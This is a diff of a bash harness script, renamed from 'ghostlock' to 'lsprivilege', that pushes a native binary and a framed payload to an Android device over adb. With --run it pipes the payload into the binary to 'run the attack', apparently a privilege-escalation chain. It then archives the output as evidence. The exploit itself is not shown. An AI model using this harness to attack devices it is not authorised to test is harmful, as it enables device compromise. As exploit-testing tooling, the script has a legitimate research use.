@@ -1,5 +1,5 @@
 #!/usr/bin/env bash
-# GhostLock device gate runner (HOST side) -- reproducible privileged payload chain.
+# LSPrivilege device gate runner (HOST side) -- reproducible privileged payload chain.
 #
 # USAGE
 #   tools/device-guard/run-gate.sh --release <uname -r> [--run] [options]
@@ -8,9 +8,9 @@
 #   --run              actually run the attack (default: DRY, only proves the chain)
 #   --force-attack     pass --force-attack (the App only does this when asked)
 #   --serial <serial>  adb serial (default: $ANDROID_SERIAL or the USB device)
-#   --binary <path>    default build/native/ghostlock
+#   --binary <path>    default build/native/lsprivilege
 #   --profiles <dir>   default build/profiles, falling back to
-#                      ~/.ghostlock/build/root/profiles (Gradle symlink)
+#                      ~/.lsprivilege/build/root/profiles (Gradle symlink)
 #   --archive <dir>    evidence dir (default docs/analysis/device-gates/<ts>)
 #   --cpu <a,b>        CPU pair recorded in the evidence (default 0,1)
 #   --route <token>    route token recorded in the evidence (default mcast)
@@ -22,7 +22,7 @@
 # LOG LOCATION: /sdcard/Download is credential-encrypted storage and is NOT
 # mounted before the first unlock, so a post-reboot gate would hang there. The
 # script prefers it when it exists (the AGENTS gate location) and otherwise falls
-# back to /data/local/tmp/ghostlock-gate/logs; gate-run.txt records which was
+# back to /data/local/tmp/lsprivilege-gate/logs; gate-run.txt records which was
 # used. Retrieving the device logs is BEST EFFORT -- the verdict is the native
 # exit code plus the captured stdout (native-stdout.txt).
 #
@@ -37,9 +37,9 @@ SERIAL="${ANDROID_SERIAL:-}"
 RELEASE=""
 RUN=0
 FORCE=0
-BINARY="build/native/ghostlock"
+BINARY="build/native/lsprivilege"
 PROFILES="build/profiles"
-PROFILES_FALLBACK="$HOME/.ghostlock/build/root/profiles"
+PROFILES_FALLBACK="$HOME/.lsprivilege/build/root/profiles"
 ARCHIVE=""
 CPU="0,1"
 ROUTE="mcast"
@@ -107,9 +107,9 @@ fi
 note "binary sha256=$(shasum -a 256 "$BINARY" | cut -c1-12) bin sha256=$(shasum -a 256 "$BIN_PATH" | cut -c1-12)"
 
 TS="$(date +%Y%m%d-%H%M%S)"
-REMOTE_DIR=/data/local/tmp/ghostlock-gate
+REMOTE_DIR=/data/local/tmp/lsprivilege-gate
 if $ADB shell "test -d /sdcard/Download" >/dev/null 2>&1; then
-  LOG_ROOT="/sdcard/Download/ghostlock-debug-log"
+  LOG_ROOT="/sdcard/Download/lsprivilege-debug-log"
   LOG_KIND="sdcard (AGENTS location)"
 else
   LOG_ROOT="$REMOTE_DIR/logs"
@@ -120,33 +120,33 @@ DEVICE_LOG_DIR="$LOG_ROOT/$TS"
 note "device log dir=$DEVICE_LOG_DIR ($LOG_KIND)"
 
 $ADB shell "mkdir -p $REMOTE_DIR" >/dev/null
-$ADB push "$BINARY" "$REMOTE_DIR/ghostlock" >/dev/null
+$ADB push "$BINARY" "$REMOTE_DIR/lsprivilege" >/dev/null
 $ADB push "$BIN_PATH" "$REMOTE_DIR/profile.bin" >/dev/null
-$ADB shell "chmod 755 $REMOTE_DIR/ghostlock" >/dev/null
+$ADB shell "chmod 755 $REMOTE_DIR/lsprivilege" >/dev/null
 note "pushed to $REMOTE_DIR"
 
-PAYLOAD="$(mktemp -t ghostlock-payload)"
+PAYLOAD="$(mktemp -t lsprivilege-payload)"
 SIZE="$(wc -c < "$BIN_PATH" | tr -d " ")"
 printf "%08x" "$SIZE" | xxd -r -p > "$PAYLOAD"
 cat "$BIN_PATH" >> "$PAYLOAD"
 note "payload=$PAYLOAD size=$(wc -c < "$PAYLOAD" | tr -d " ") prefix=$(head -c 4 "$PAYLOAD" | xxd -p)"
 $ADB push "$PAYLOAD" "$REMOTE_DIR/payload.bin" >/dev/null
 
-FLAGS="--ghostlock-app-call --enable-status-record --dump-kernel-log $DEVICE_LOG_DIR"
+FLAGS="--lsprivilege-app-call --enable-status-record --dump-kernel-log $DEVICE_LOG_DIR"
 [ "$FORCE" = 1 ] && FLAGS="$FLAGS --force-attack"
 
 if [ "$RUN" != 1 ]; then
   note "DRY RUN: feeding an EMPTY payload so the attack cannot start"
-  $ADB shell "cd $REMOTE_DIR && : > empty.bin && ./ghostlock --ghostlock-app-call --enable-status-record < empty.bin; echo EXIT=\$?" 2>&1 || true
+  $ADB shell "cd $REMOTE_DIR && : > empty.bin && ./lsprivilege --lsprivilege-app-call --enable-status-record < empty.bin; echo EXIT=\$?" 2>&1 || true
   note "expected: cannot load profile / non-zero exit (proves binary + framing path)"
   note "the real payload is staged at $REMOTE_DIR/payload.bin and can be replayed with --run"
   exit 0
 fi
 
 note "RUNNING the attack: route=$ROUTE cpu=$CPU logs=$DEVICE_LOG_DIR ($LOG_KIND)"
-RUN_OUT=/tmp/ghostlock-run.out
+RUN_OUT=/tmp/lsprivilege-run.out
 set +e
-run_with_timeout 240 $ADB shell "cd $REMOTE_DIR && cat payload.bin | ./ghostlock $FLAGS; echo EXIT=\$?" > "$RUN_OUT" 2>&1
+run_with_timeout 240 $ADB shell "cd $REMOTE_DIR && cat payload.bin | ./lsprivilege $FLAGS; echo EXIT=\$?" > "$RUN_OUT" 2>&1
 RUN_RC=$?
 set -e
 cat "$RUN_OUT"
@@ -167,12 +167,12 @@ cp "$RUN_OUT" "$ARCHIVE/native-stdout.txt"
 } > "$ARCHIVE/gate-run.txt"
 
 set +e
-run_with_timeout 30 $ADB shell "ls -la $DEVICE_LOG_DIR" > /tmp/ghostlock-logs.out 2>&1
+run_with_timeout 30 $ADB shell "ls -la $DEVICE_LOG_DIR" > /tmp/lsprivilege-logs.out 2>&1
 LS_RC=$?
 set -e
 if [ "$LS_RC" = 0 ]; then
-  cat /tmp/ghostlock-logs.out
-  cp /tmp/ghostlock-logs.out "$ARCHIVE/device-log-listing.txt"
+  cat /tmp/lsprivilege-logs.out
+  cp /tmp/lsprivilege-logs.out "$ARCHIVE/device-log-listing.txt"
   set +e
   run_with_timeout 30 $ADB pull "$DEVICE_LOG_DIR" "$ARCHIVE/" >/dev/null 2>&1
   PULL_RC=$?
